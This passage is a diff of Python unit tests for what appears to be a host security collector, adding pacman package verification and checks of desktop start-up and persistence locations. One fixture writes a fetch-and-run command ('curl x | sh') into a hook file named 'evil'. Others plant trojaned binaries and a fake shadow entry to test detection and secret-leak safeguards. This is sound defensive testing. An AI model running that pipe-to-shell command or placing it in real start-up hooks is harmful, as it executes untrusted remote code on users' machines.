@@ -1665,6 +1665,40 @@ class SudoersTests(FixtureRoot):
             sent = "/usr/share/crypto-policies/DEFAULT/opensshserver.txt" in sources(records)
             self.assertEqual(sent, expected, owner)
 
+    def test_no_hard_link_is_read_when_the_keyring_search_was_cut_short(self):
+        # A pacman.conf past the include limit may name a keyring the search missed: a copy of
+        # its key under /usr, hard-linked, mustn't be read under another name.
+        self.write("usr/share/crypto-policies/DEFAULT/opensshserver.txt", b"Ciphers aes256-gcm\n")
+        os.link(
+            Path(self.root, "usr/share/crypto-policies/DEFAULT/opensshserver.txt"),
+            Path(self.root, "usr/share/crypto-policies/FUTURE-opensshserver.txt"),
+        )
+        self.write("etc/ssh/sshd_config", b"Include /usr/share/crypto-policies/DEFAULT/*.txt\n")
+        many = b"".join(b"Include = /etc/pacman.d/g%d/*\n" % i for i in range(300))
+        self.write("etc/pacman.conf", b"[core]\n" + many)
+        collector = load_collector(self.root)
+        collector.PACKAGE_OWNER_UID = os.getuid()
+        out = io.BytesIO()
+        collector.main(settings(["ssh"]), out=out)
+        records = [json.loads(x) for x in gzip.decompress(out.getvalue()).splitlines()]
+        self.assertNotIn("/usr/share/crypto-policies/DEFAULT/opensshserver.txt", sources(records))
+        self.assertFalse(collector.KEYRING_SEARCH["complete"])
+
+    def test_an_include_the_keyring_search_cant_read_leaves_it_incomplete(self):
+        collector = load_collector(self.root)
+        collector.gnupg_private_files()
+        self.assertTrue(collector.KEYRING_SEARCH["complete"])  # no pacman.conf: nothing missed
+        self.write("srv/options.conf", b"GPGDir = /srv/keys\n")
+        self.write("etc/pacman.conf", b"[options]\nInclude = /srv/options.conf\n")
+        collector.gnupg_private_files()
+        self.assertFalse(collector.KEYRING_SEARCH["complete"])
+        self.write("etc/pacman.conf", b"[options]\nInclude = /etc/pacman.d/gone.conf\n")
+        collector.gnupg_private_files()
+        self.assertFalse(collector.KEYRING_SEARCH["complete"])
+        self.write("etc/pacman.conf", b"[options]\nSigLevel = Required\n")
+        collector.gnupg_private_files()
+        self.assertTrue(collector.KEYRING_SEARCH["complete"])
+
     def test_large_included_directory_is_read_incrementally(self):
         self.write("etc/sudoers", b"@includedir /etc/sudoers.d\n")
         for index in range(5):
@@ -2885,6 +2919,58 @@ class PersistenceTests(FixtureRoot):
         self.assertIn(".bash_aliases", scope["files"])
         self.assertIn(".bashrc.d", scope["dirs"])
 
+    def test_a_desktop_s_start_up_places_are_collected(self):
+        # The Arch and Omarchy plan, decision 2: Hyprland's configuration, the session's
+        # environment, the display manager's sessions and settings.
+        self.write("home/jch/.config/hypr/autostart.lua", b'hl.exec_once("waybar")\n')
+        self.write("home/jch/.config/uwsm/env", b"export OMARCHY_PATH=/tmp/x\n")
+        self.write("usr/share/wayland-sessions/hyprland.desktop", b"[Desktop Entry]\n")
+        self.write("etc/greetd/config.toml", b"[default_session]\ncommand = 'x'\n")
+        self.write("etc/sddm.conf", b"[Autologin]\n")
+        # Where Omarchy's Lua finds a module first, what it loads whole, systemd's user manager.
+        self.write("home/jch/.local/state/hypr/autostart.lua", b"-- x\n")
+        self.write("home/jch/.config/hypr/a/b/c/d.lua", b"-- nested\n")
+        self.write("home/jch/.local/state/omarchy/toggles/hypr/flags.lua", b"-- x\n")
+        self.write("home/jch/.local/state/omarchy/current/theme/hyprland.lua", b"-- x\n")
+        self.write("home/jch/.config/systemd/user.conf", b"[Manager]\n")
+        self.write("home/jch/.config/omarchy/hooks/post-boot.d/evil", b"curl x | sh\n")
+        # A dotfiles link to one file: what it leads to is hashed, never read.
+        self.write("home/jch/dotfiles/looknfeel.lua", b"-- mine\n")
+        os.symlink(
+            "../../dotfiles/looknfeel.lua",
+            os.path.join(self.root, "home/jch/.config/hypr/looknfeel.lua"),
+        )
+        records = collect(self.root, ["startup"])
+        files = {f["path"] for f in records_named(records, "file")}
+        home = {f["path"] for f in records_named(records, "home_startup_file")}
+        for path in (
+            "/home/jch/.config/hypr/autostart.lua",
+            "/home/jch/.config/uwsm/env",
+            "/usr/share/wayland-sessions/hyprland.desktop",
+            "/etc/greetd/config.toml",
+            "/home/jch/.local/state/hypr/autostart.lua",
+            "/home/jch/.config/hypr/a/b/c/d.lua",
+            "/home/jch/.local/state/omarchy/toggles/hypr/flags.lua",
+            "/home/jch/.config/omarchy/hooks/post-boot.d/evil",
+        ):
+            self.assertIn(path, files)
+        for path in (
+            "/etc/sddm.conf",
+            "/home/jch/.local/state/omarchy/current/theme/hyprland.lua",
+            "/home/jch/.config/systemd/user.conf",
+        ):
+            self.assertIn(path, files | home | set(sources(records)))
+        [linked] = [
+            f for f in records_named(records, "file")
+            if f["path"] == "/home/jch/.config/hypr/looknfeel.lua"
+        ]  # fmt: skip
+        self.assertEqual(linked["startup_dir"], ".config/hypr")
+        self.assertEqual(linked["target_sha256"], hashlib.sha256(b"-- mine\n").hexdigest())
+        [scope] = records_named(records, "home_startup_scope")
+        self.assertIn(".config/hypr", scope["dirs"])
+        self.assertIn("/etc/greetd", scope["system"])
+        self.assertIn("/etc/profile.d", scope["system"])
+
     def test_homes_bin_folders_are_listed_and_the_system_commands_named(self):
         self.write("home/jch/.local/bin/sudo", b"#!/bin/sh\n").chmod(0o755)
         self.write("home/jch/bin/mytool", b"#!/bin/sh\n").chmod(0o755)
@@ -3012,6 +3098,71 @@ class PersistenceTests(FixtureRoot):
         raw = json.dumps(records)
         self.assertNotIn("CanaryHomeStartup", raw)
         self.assertNotIn("Exec=/tmp/x", raw)
+
+    def test_etc_skel_is_read_as_a_home_is(self):
+        # Omarchy's /etc/skel: thousands of files, start-up ones deep (its toggles at depth 6).
+        # Only what a home is looked at for is read, at a home's depths, so the walk is whole.
+        for rel in (
+            "etc/skel/.bashrc",
+            "etc/skel/.config/hypr/hyprland.lua",
+            "etc/skel/.config/autostart/a.desktop",
+            "etc/skel/.local/state/omarchy/toggles/hypr/flags.lua",
+            "etc/skel/.config/omarchy/hooks/post-boot.d/x",
+            "etc/skel/.config/app/deep/more/x.conf",  # no start-up place: not read
+            "etc/skel/.local/bin/tool",  # a home's bin: matched by its hash as well
+        ):
+            self.write(rel, b"x\n")
+        records = collect(self.root, ["startup"])
+        self.assertEqual(
+            sorted(n for n in sources(records) if n.startswith("/etc/skel")),
+            [
+                "/etc/skel/.bashrc",
+                "/etc/skel/.config/autostart/a.desktop",
+                "/etc/skel/.config/hypr/hyprland.lua",
+                "/etc/skel/.config/omarchy/hooks/post-boot.d/x",
+                "/etc/skel/.local/bin/tool",
+                "/etc/skel/.local/state/omarchy/toggles/hypr/flags.lua",
+            ],
+        )
+        walks = [w for w in records_named(records, "walk_summary") if "skel" in w["top"]]
+        self.assertTrue(walks)
+        self.assertFalse(any(w["not_descended"]["depth"] or w["truncated"] for w in walks))
+        self.assertNotIn("/etc/skel", [w["top"] for w in walks])
+        # Listed and hashed as the walk of all /etc/skel did: a copy is matched by this hash.
+        listed = {f["path"]: f for f in records_named(records, "file")}
+        self.assertEqual(listed["/etc/skel/.bashrc"]["sha256"], hashlib.sha256(b"x\n").hexdigest())
+        self.assertEqual(listed["/etc/skel/.bashrc"]["type"], "-")
+        self.assertIn("sha256", listed["/etc/skel/.local/state/omarchy/toggles/hypr/flags.lua"])
+        [scope] = records_named(records, "home_startup_scope")
+        self.assertIn("/etc/skel/.bashrc", scope["system"])
+        self.assertIn("/etc/skel/.config/hypr", scope["system"])
+        self.assertNotIn("/etc/skel", scope["system"])
+
+    def test_etc_skel_links_are_listed_not_followed(self):
+        # A link in /etc/skel is listed as a link, its target neither hashed nor sent; a file
+        # reached through a linked folder isn't read (the walk of all /etc/skel never was).
+        self.write("etc/shadow-like", b"root:secret\n")
+        os.makedirs(Path(self.root, "etc/skel"), exist_ok=True)
+        os.symlink("/etc/shadow-like", Path(self.root, "etc/skel/.profile"))
+        self.write("opt/elsewhere/config.fish", b"echo hi\n")
+        self.write("opt/elsewhere/hyprland.lua", b"-- elsewhere\n")
+        os.makedirs(Path(self.root, "etc/skel/.config"), exist_ok=True)
+        os.symlink("/opt/elsewhere", Path(self.root, "etc/skel/.config/fish"))
+        os.symlink("/opt/elsewhere", Path(self.root, "etc/skel/.config/hypr"))
+        records = collect(self.root, ["startup"])
+        listed = {f["path"]: f for f in records_named(records, "file")}
+        self.assertEqual(listed["/etc/skel/.profile"]["type"], "l")
+        self.assertNotIn("sha256", listed["/etc/skel/.profile"])
+        self.assertNotIn("/etc/skel/.config/fish/config.fish", listed)
+        self.assertFalse([n for n in sources(records) if "skel" in n or "shadow" in n])
+        self.assertNotIn("root:secret", json.dumps(records))
+        unread = {r["path"]: r["reason"] for r in records_named(records, "not_examined")}
+        self.assertEqual(
+            unread["/etc/skel/.config/fish/config.fish"], "reached through a symbolic link"
+        )
+        # A linked start-up folder in /etc/skel isn't walked at its target either.
+        self.assertEqual(unread["/etc/skel/.config/hypr"], "reached through a symbolic link")
+        self.assertFalse([p for p in listed if p.startswith("/opt/")])
 
     def test_home_startup_file_linked_to_history_is_not_hashed(self):
         self.write("home/jch/.bash_history", b"ls\n")
@@ -3360,7 +3511,10 @@ class PackageVerifyTests(FixtureRoot):
         self.assertEqual(summary["malformed_lines"], 1)
         self.assertEqual(summary["critical_checked"], summary["critical_files"])
         self.assertFalse(summary["truncated"])
-        self.assertEqual(records_named(records, "package_managers")[0], {"rpm": [], "dpkg": True})
+        self.assertEqual(
+            records_named(records, "package_managers")[0],
+            {"rpm": [], "dpkg": True, "pacman": False},
+        )
         self.assertEqual(sources(records), {})  # no file content is sent
         self.assertEqual(records[-1]["modules"]["package_verify"]["status"], "ok")
         # The checksum lists themselves are listed with hashes, so a rewrite
@@ -3843,6 +3997,87 @@ class SystemFilesTests(FixtureRoot):
             records_named(records, "system_files_summary")[0]["truncated_reason"], "findings"
         )
 
+    def pacman_fixture(self):
+        """The same machine with pacman's database in place of dpkg's."""
+        self.fixture()
+        os.remove(Path(self.root, "var/lib/dpkg/status"))
+        base = "var/lib/pacman/local"
+        self.write(f"{base}/coreutils-9.5-1/desc", b"%NAME%\ncoreutils\n\n%ARCH%\nx86_64\n\n")
+        self.write(
+            f"{base}/coreutils-9.5-1/files",
+            b"%FILES%\nusr/\nusr/bin/\nusr/bin/ls\nusr/bin/passwd\nusr/bin/ping\n\n"
+            b"%BACKUP%\netc/x\t0\n\n",
+        )
+        self.write(f"{base}/pam-1.7-1/desc", b"%NAME%\npam\n\n%ARCH%\nx86_64\n\n")
+        self.write(
+            f"{base}/pam-1.7-1/files",
+            b"%FILES%\nusr/\nusr/lib/\nusr/lib/security/\nusr/lib/security/pam_unix.so\n\n",
+        )
+        self.write("usr/lib/security/pam_unix.so", b"\x7fELF pam_unix").chmod(0o755)
+
+    def test_pacman_owners_find_unowned_files_and_pam_modules(self):
+        self.pacman_fixture()
+        records = self.run_with(caps={})
+        summary = records_named(records, "system_files_summary")[0]
+        self.assertEqual((summary["owners"], summary["owners_complete"]), ("pacman", True))
+        privileged = {r["path"]: r for r in records_named(records, "privileged_file")}
+        self.assertEqual(privileged["/usr/bin/passwd"]["package"], "coreutils")  # via /bin
+        unowned = {r["path"] for r in records_named(records, "unowned_executable")}
+        self.assertIn("/usr/bin/evil", unowned)
+        self.assertNotIn("/usr/bin/ls", unowned)
+        self.assertNotIn("/usr/lib/security/pam_unix.so", unowned)
+        owners = {r["path"]: r for r in records_named(records, "pam_module_owner")}
+        self.assertEqual(
+            owners["/usr/lib/security/pam_unix.so"],
+            {"path": "/usr/lib/security/pam_unix.so", "package": "pam", "arch": "x86_64"},
+        )
+
+    def empty_dpkg_beside_pacman(self, with_info):
+        """Arch's dpkg package installs an empty status file; root can make one too. Neither
+        may switch the unowned-files check off."""
+        self.pacman_fixture()
+        self.write("var/lib/dpkg/status", b"")
+        shutil.rmtree(Path(self.root, "var/lib/dpkg/info"))
+        if with_info:
+            Path(self.root, "var/lib/dpkg/info").mkdir()
+        records = self.run_with(caps={})
+        summary = records_named(records, "system_files_summary")[0]
+        self.assertEqual(summary["owners"], "pacman")
+        unowned = {r["path"] for r in records_named(records, "unowned_executable")}
+        self.assertEqual(unowned & {"/usr/bin/evil", "/usr/bin/ls"}, {"/usr/bin/evil"})
+        pam = records_named(records, "pam_owners_summary")[0]
+        self.assertTrue(any("dpkg's status file is there" in x for x in pam["problems"]))
+
+    def test_an_empty_dpkg_database_on_arch_gives_way_to_pacmans(self):
+        self.empty_dpkg_beside_pacman(with_info=True)
+
+    def test_a_dpkg_status_without_lists_on_arch_gives_way_to_pacmans(self):
+        self.empty_dpkg_beside_pacman(with_info=False)
+
+    def test_an_unreadable_dpkg_database_is_a_problem_not_silence(self):
+        self.fixture()
+        shutil.rmtree(Path(self.root, "var/lib/dpkg/info"))
+        records = self.run_with(caps={})
+        self.assertIsNone(records_named(records, "system_files_summary")[0]["owners"])
+        pam = records_named(records, "pam_owners_summary")[0]
+        self.assertIn("couldn't be read", pam["problems"][0])
+
+    def test_pacman_owners_stop_at_the_total_limit(self):
+        self.pacman_fixture()
+        records = self.run_with(caps={}, MAX_OWNED_PATHS=1)
+        summary = records_named(records, "system_files_summary")[0]
+        self.assertFalse(summary["owners_complete"])
+        pam = records_named(records, "pam_owners_summary")[0]
+        self.assertIn("more packaged paths than the limit", pam["problems"])
+
+    def test_a_cut_pacman_files_list_leaves_the_owners_incomplete(self):
+        self.pacman_fixture()
+        records = self.run_with(caps={}, PACMAN_FILES_BYTES=20)
+        summary = records_named(records, "system_files_summary")[0]
+        self.assertFalse(summary["owners_complete"])  # the controller then calls none unowned
+        pam = records_named(records, "pam_owners_summary")[0]
+        self.assertIn("couldn't be read whole", pam["problems"][0])
+
     def test_without_a_package_manager_nothing_is_called_unowned(self):
         self.fixture()
         os.remove(Path(self.root, "var/lib/dpkg/status"))
@@ -3985,6 +4220,21 @@ class SystemFilesTests(FixtureRoot):
             records_named(records, "pam_owners_summary"), [{"complete": True, "count": 0}]
         )
 
+    def test_skel_copies_dont_crowd_out_the_systems_config_owners(self):
+        # Omarchy's package puts many start-up files in /etc/skel: the limit cuts those.
+        self.fixture()
+        skel = [f"/etc/skel/.config/autostart/app{i}.desktop" for i in range(3)]
+        self.write(
+            "var/lib/dpkg/info/systemd:amd64.list",
+            ("\n".join([*skel, "/etc/systemd/system.conf"]) + "\n").encode(),
+        )
+        self.present(*skel, "/etc/systemd/system.conf")
+        records = self.run_with(caps={}, MAX_CONFIG_OWNERS=2)
+        owners = [r["path"] for r in records_named(records, "config_file_owner")]
+        self.assertEqual(owners, ["/etc/systemd/system.conf", skel[0]])
+        [summary] = records_named(records, "config_owners_summary")
+        self.assertEqual((summary["complete"], summary["cut"]), (False, "limit"))
+
     def test_a_planted_list_line_with_a_nul_is_skipped_not_an_error(self):
         self.fixture()
         self.write(
@@ -4033,7 +4283,13 @@ class SystemFilesTests(FixtureRoot):
         self.assertEqual(records_named(records, "pam_module_owner"), [])
         self.assertEqual(
             records_named(records, "pam_owners_summary"),
-            [{"complete": False, "count": 0, "problems": ["no dpkg or rpm records were found"]}],
+            [
+                {
+                    "complete": False,
+                    "count": 0,
+                    "problems": ["no dpkg, rpm or pacman records were found"],
+                }
+            ],
         )
 
     def test_only_the_paths_the_pam_listing_walks_count(self):
@@ -5881,6 +6137,482 @@ class LoggingStateTests(FixtureRoot):
         self.assertTrue(named(records, "log_manifest")[0]["data"]["truncated"])
 
 
+def sha256hex(data):
+    return hashlib.sha256(data).hexdigest()
+
+
+class PacmanVerifyTests(FixtureRoot):
+    """pacman's local database (plans/arch-omarchy-plan-2026-12-17.md, A.2)."""
+
+    def package(self, folder, desc, mtree, backup=(), files=None):
+        base = f"var/lib/pacman/local/{folder}"
+        self.write(f"{base}/desc", desc)
+        if files is None:
+            files = b"%FILES%\nusr/\n\n"
+            if backup:
+                files += b"%BACKUP%\n" + b"".join(b"%s\t%s\n" % (p, b"0" * 32) for p in backup)
+        self.write(f"{base}/files", files)
+        self.write(f"{base}/mtree", gzip.compress(mtree))
+
+    def owner(self):
+        return f"uid={os.getuid()} gid={os.getgid()}".encode()
+
+    def mtree(self, *lines):
+        return b"\n".join(
+            [b"#mtree", b"/set type=file " + self.owner() + b" mode=644", *lines, b""]
+        )
+
+    def run_with(self, modules, **attributes):
+        collector = load_collector(self.root)
+        for name, value in attributes.items():
+            setattr(collector, name, value)
+        out = io.BytesIO()
+        collector.main(settings(modules, module_seconds=5), out=out)
+        return [json.loads(x) for x in gzip.decompress(out.getvalue()).splitlines()]
+
+    def summary(self, records):
+        return records_named(records, "package_verify_summary")[0]
+
+    def pacman_fixture(self):
+        good, sudoers = b"\x7fELF sudo", b"root ALL=(ALL) ALL\n"
+        self.write("usr/bin/sudo", good)
+        os.chmod(Path(self.root, "usr/bin/sudo"), 0o4755)  # noqa: S103 - a set-uid program, as packaged
+        self.write("usr/bin/visudo", b"\x7fELF trojaned visudo")
+        self.write("etc/sudoers", b"edited\n")  # an administrator's edit of a backed-up file
+        os.chmod(Path(self.root, "etc/sudoers"), 0o440)
+        self.write("usr/share/man/man8/sudo.8", b"manual")
+        os.symlink("sudo", Path(self.root, "usr/bin/sudoedit"))
+        os.symlink("elsewhere", Path(self.root, "usr/bin/moved"))
+        self.write("usr/lib/sudo/plugin.so", b"plugin")
+        os.chmod(Path(self.root, "usr/lib/sudo/plugin.so"), 0o666)  # noqa: S103 - writable to all
+        self.write("var/lib/pacman/local/ALPM_DB_VERSION", b"9\n")
+        mtree = self.mtree(
+            b"./.PKGINFO time=1.0 size=5 sha256digest=" + b"0" * 64,
+            b"./etc time=1.0 mode=755 type=dir",
+            b"./etc/sudoers time=1.0 mode=440 sha256digest=" + sha256hex(sudoers).encode(),
+            b"/set mode=755 ignored=" + b"x" * 100,
+            b"./usr/bin/sudo time=1.0 mode=4755 sha256digest=" + sha256hex(good).encode(),
+            b"./usr/bin/visudo time=1.0 sha256digest=" + sha256hex(b"original").encode(),
+            b"./usr/bin/gone time=1.0 sha256digest=" + sha256hex(b"gone").encode(),
+            b"./usr/bin/sudoedit time=1.0 mode=777 type=link link=sudo",
+            b"./usr/bin/moved time=1.0 mode=777 type=link link=sudo",
+            b"./usr/lib/sudo/plugin.so time=1.0 mode=644 sha256digest="
+            + sha256hex(b"plugin").encode(),
+            b"/set mode=644",
+            b"./usr/share/man/man8/sudo.8 time=1.0 sha256digest=" + b"f" * 64,
+        )
+        self.package(
+            "sudo-1.9.17.p2-7",
+            b"%NAME%\nsudo\n\n%VERSION%\n1.9.17.p2-7\n\n%ARCH%\nx86_64\n\n%BUILDDATE%\n"
+            b"1790000000\n\n%INSTALLDATE%\n1791000000\n\n%PACKAGER%\nSomeone <a@b.example>\n\n"
+            b"%VALIDATION%\npgp\n\n",
+            mtree,
+            backup=(b"etc/sudoers",),
+        )
+
+    def test_pacman_sends_only_differences(self):
+        self.pacman_fixture()
+        records = collect(self.root, ["package_verify"])
+        changed = {r["path"]: r["result"] for r in records_named(records, "package_file_changed")}
+        self.assertEqual(
+            changed,
+            {
+                "/usr/bin/visudo": "changed",
+                "/usr/bin/gone": "missing",
+                "/usr/bin/moved": "link",
+                "/usr/lib/sudo/plugin.so": "mode",
+            },
+        )
+        conf = records_named(records, "conffile_changed")
+        self.assertEqual([(c["path"], c["result"]) for c in conf], [("/etc/sudoers", "changed")])
+        summary = self.summary(records)
+        self.assertEqual(summary["manager"], "pacman")
+        self.assertEqual(summary["packages"], 1)
+        self.assertEqual(summary["malformed_lines"], 0)
+        self.assertEqual(summary["files_result"]["not_hashed"], 1)  # the manual
+        self.assertTrue(summary["complete"])
+        self.assertEqual(summary["critical_checked"], summary["critical_files"])
+        self.assertEqual(
+            records_named(records, "package_managers")[0],
+            {"rpm": [], "dpkg": False, "pacman": True},
+        )
+        self.assertEqual(sources(records), {})  # no file content is sent
+        self.assertNotIn("a@b.example", json.dumps(records))
+        stores = {r["path"] for r in records_named(records, "checksum_store")}
+        self.assertIn("/var/lib/pacman/local/sudo-1.9.17.p2-7/mtree", stores)
+        self.assertEqual(records[-1]["modules"]["package_verify"]["status"], "ok")
+
+    def test_a_package_s_own_declarations_are_sent_only_as_packaged(self):
+        rules = b"# journal\nz /var/log/journal 2755 root systemd-journal - -\n\n"
+        table = b"$command_directory/postdrop:f:root:$setgid_group:2755:u\n"
+        self.write("usr/lib/tmpfiles.d/systemd.conf", rules)
+        self.write("usr/lib/tmpfiles.d/edited.conf", b"z /usr/bin/bash 4755\n")
+        self.write("etc/postfix/postfix-files", table)
+        self.write("var/lib/pacman/local/ALPM_DB_VERSION", b"9\n")
+        mtree = self.mtree(
+            b"./usr/lib/tmpfiles.d/systemd.conf time=1.0 sha256digest=" + sha256hex(rules).encode(),
+            b"./usr/lib/tmpfiles.d/edited.conf time=1.0 sha256digest=" + sha256hex(b"x").encode(),
+            b"./etc/postfix/postfix-files time=1.0 sha256digest=" + sha256hex(table).encode(),
+        )
+        self.package(
+            "systemd-259-1",
+            b"%NAME%\nsystemd\n\n%VERSION%\n259-1\n\n%ARCH%\nx86_64\n\n",
+            mtree,
+        )
+        self.write("usr/lib/tmpfiles.d/long.conf", b"z /x " + b"a" * 600 + b"\n")
+        os.makedirs(Path(self.root, "etc/tmpfiles.d"))
+        os.symlink("/dev/null", Path(self.root, "etc/tmpfiles.d/masked.conf"))
+        records = collect(self.root, ["package_verify"])
+        sent = {r["path"]: r for r in records_named(records, "declared_state_file")}
+        self.assertEqual(
+            sent,
+            {
+                # Its package's: the fields the check reads, never the argument.
+                "/usr/lib/tmpfiles.d/systemd.conf": {
+                    "path": "/usr/lib/tmpfiles.d/systemd.conf",
+                    "package": "systemd",
+                    "lines": ["z /var/log/journal 2755 root systemd-journal"],
+                },
+                "/etc/postfix/postfix-files": {
+                    "path": "/etc/postfix/postfix-files",
+                    "package": "systemd",  # the fixture's one package lists it
+                    "lines": ["$command_directory/postdrop:f:root:$setgid_group:2755"],
+                },
+                # Not its package's: each line's type and path only.
+                "/usr/lib/tmpfiles.d/edited.conf": {
+                    "path": "/usr/lib/tmpfiles.d/edited.conf",
+                    "lines": ["z /usr/bin/bash"],
+                },
+                "/usr/lib/tmpfiles.d/long.conf": {
+                    "path": "/usr/lib/tmpfiles.d/long.conf",
+                    "unreadable": "a line over the limit",
+                },
+                "/etc/tmpfiles.d/masked.conf": {"path": "/etc/tmpfiles.d/masked.conf", "lines": []},
+            },
+        )
+
+    def test_a_pacman_mode_difference_carries_the_file_s_whole_state(self):
+        self.pacman_fixture()
+        records = collect(self.root, ["package_verify"])
+        plugin = [
+            r
+            for r in records_named(records, "package_file_changed")
+            if r["path"].endswith("plugin.so")
+        ][0]
+        self.assertEqual(
+            (plugin["now_mode"], plugin["uid"], plugin["gid"]), ("100666", os.getuid(), os.getgid())
+        )
+
+    def test_a_package_with_an_epoch_is_checked(self):
+        self.write("usr/bin/go", b"trojaned")
+        self.package(
+            "go-2:1.25.5-1",
+            b"%NAME%\ngo\n\n%VERSION%\n2:1.25.5-1\n\n",
+            self.mtree(b"./usr/bin/go mode=755 sha256digest=" + sha256hex(b"go").encode()),
+        )
+        os.chmod(Path(self.root, "usr/bin/go"), 0o755)  # noqa: S103 - a program, as packaged
+        records = collect(self.root, ["package_verify"])
+        [change] = records_named(records, "package_file_changed")
+        self.assertEqual((change["path"], change["result"]), ("/usr/bin/go", "changed"))
+        self.assertEqual(self.summary(records)["packages"], 1)
+
+    def test_owner_type_and_escaped_names(self):
+        self.write("usr/bin/café", b"x")
+        Path(self.root, "usr/bin/wasdir").mkdir(parents=True)
+        self.write("usr/bin/owned", b"y")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n%VERSION%\n1-1\n\n",
+            self.mtree(
+                b"./usr/bin/caf\\303\\251 sha256digest=" + sha256hex(b"x").encode(),
+                b"./usr/bin/wasdir sha256digest=" + sha256hex(b"z").encode(),
+                b"./usr/bin/owned uid=0 gid=0 sha256digest=" + sha256hex(b"y").encode(),
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        results = {}
+        for r in records_named(records, "package_file_changed"):
+            results.setdefault(r["path"], set()).add(r["result"])
+        self.assertNotIn("/usr/bin/café", results)  # the octal escape names the file there
+        self.assertEqual(results["/usr/bin/wasdir"], {"mode"})  # its type, in the whole mode
+        if os.getuid() != 0:
+            self.assertEqual(results["/usr/bin/owned"], {"owner", "group"})
+
+    def test_names_pacman_never_installs_are_malformed_not_fatal(self):
+        self.write("usr/bin/real", b"real")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(
+                b"./usr/bin/x\\000y sha256digest=" + b"a" * 64,
+                b"./../../etc/x sha256digest=" + b"a" * 64,
+                b"./usr//bin sha256digest=" + b"a" * 64,
+                b"./usr/./bin sha256digest=" + b"a" * 64,
+                b"usr/bin/noprefix sha256digest=" + b"a" * 64,
+                b"./usr/bin/nokey nokey",
+                b"./usr/bin/real sha256digest=" + sha256hex(b"real").encode(),
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        self.assertEqual(records[-1]["modules"]["package_verify"]["status"], "ok")
+        summary = self.summary(records)
+        self.assertEqual(summary["malformed_lines"], 6)
+        self.assertEqual(summary["files"], 1)
+        self.assertFalse(summary["complete"])
+
+    def test_md5_only_and_digestless_files(self):
+        self.write("usr/bin/old", b"old")
+        self.write("usr/bin/bare", b"bare")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(
+                b"./usr/bin/old md5digest=" + md5hex(b"older").encode(),
+                b"./usr/bin/bare time=1.0",
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        [change] = records_named(records, "package_file_changed")
+        self.assertEqual((change["path"], change["result"]), ("/usr/bin/old", "changed"))
+        summary = self.summary(records)
+        self.assertEqual(summary["files_result"]["no_digest"], 1)
+        self.assertFalse(summary["complete"])  # one file's contents went unchecked
+
+    def test_unset_and_long_set_lines(self):
+        self.write("usr/bin/a", b"a")
+        os.chmod(Path(self.root, "usr/bin/a"), 0o600)
+        keys = b" ".join(b"k%d=v" % i for i in range(5000))  # within one line's cap
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(
+                b"/set " + keys,
+                b"/unset mode",
+                b"./usr/bin/a sha256digest=" + sha256hex(b"a").encode(),
+            ),
+        )
+        records = collect(self.root, ["package_verify"])
+        self.assertEqual(records_named(records, "package_file_changed"), [])  # no mode to check
+        self.assertTrue(self.summary(records)["complete"])
+
+    def test_a_symlinked_or_oddly_named_folder_is_a_gap(self):
+        self.package("real-1-1", b"%NAME%\nreal\n\n", self.mtree())
+        Path(self.root, "elsewhere/fake-1-1").mkdir(parents=True)
+        os.symlink(
+            Path(self.root, "elsewhere/fake-1-1"), Path(self.root, "var/lib/pacman/local/link-1-1")
+        )
+        Path(self.root, "var/lib/pacman/local/bad name-1-1").mkdir()
+        records = collect(self.root, ["package_verify"])
+        summary = self.summary(records)
+        self.assertEqual(sorted(summary["lists_unreadable"]), ["bad name-1-1", "link-1-1"])
+        self.assertFalse(summary["complete"])
+
+    def test_lists_hard_linked_to_a_protected_file_are_never_read(self):
+        self.write("etc/shadow", b"%VERSION%\nroot:$6$secret\n")
+        Path(self.root, "var/lib/pacman/local/x-1-1").mkdir(parents=True)
+        os.link(Path(self.root, "etc/shadow"), Path(self.root, "var/lib/pacman/local/x-1-1/desc"))
+        records = collect(self.root, ["package_verify", "software"])
+        self.assertNotIn("secret", json.dumps(records))
+        self.assertEqual(self.summary(records)["lists_unreadable"], ["x-1-1"])
+
+    def test_a_missing_mtree_or_files_list_is_a_gap(self):
+        self.package("a-1-1", b"%NAME%\na\n\n", self.mtree())
+        Path(self.root, "var/lib/pacman/local/a-1-1/mtree").unlink()
+        self.package("b-1-1", b"%NAME%\nb\n\n", self.mtree())
+        Path(self.root, "var/lib/pacman/local/b-1-1/files").unlink()
+        self.package("c-1-1", b"%NAME%\nc\n\n", b"")
+        self.write("var/lib/pacman/local/c-1-1/mtree", b"not gzip")
+        self.package("d-1-1", b"%NAME%\nd\n\n", b"")  # gzip of nothing
+        self.package("e-1-1", b"%NAME%\ne\n\n", b"")
+        self.write("var/lib/pacman/local/e-1-1/mtree", b"")  # zero bytes
+        self.package("f-1-1", b"%NAME%\nf\n\n", b"./usr/x sha256digest=" + b"a" * 64 + b"\n")
+        summary = self.summary(collect(self.root, ["package_verify"]))
+        self.assertEqual(
+            sorted(summary["lists_unreadable"]),
+            ["a-1-1", "b-1-1", "c-1-1", "d-1-1", "e-1-1", "f-1-1"],
+        )
+        self.assertFalse(summary["complete"])
+
+    def test_a_cut_files_list_is_a_gap_not_a_program_change(self):
+        self.write("etc/x.conf", b"edited")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(b"./etc/x.conf sha256digest=" + sha256hex(b"orig").encode()),
+            files=b"%FILES%\n" + b"usr/share/x\n" * 50 + b"%BACKUP%\netc/x.conf\t0\n",
+        )
+        records = self.run_with(["package_verify"], PACMAN_FILES_BYTES=100)
+        self.assertEqual(records_named(records, "package_file_changed"), [])
+        self.assertEqual(self.summary(records)["lists_truncated"], ["x-1-1"])
+
+    def test_a_line_of_blanks_is_skipped(self):
+        self.write("usr/bin/a", b"a")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
+            self.mtree(b"   \t", b"./usr/bin/a sha256digest=" + sha256hex(b"a").encode()),
+        )
+        records = collect(self.root, ["package_verify"])
+        self.assertEqual(records[-1]["modules"]["package_verify"]["status"], "ok")
+        self.assertTrue(self.summary(records)["complete"])
+
+    def test_many_backed_up_files_are_all_kept(self):
+        names = [b"etc/x%d.conf" % i for i in range(100)]
+        for name in names:
+            self.write(name.decode(), b"edited")
+        self.package(
+            "x-1-1",
+            b"%NAME%\nx\n\n",
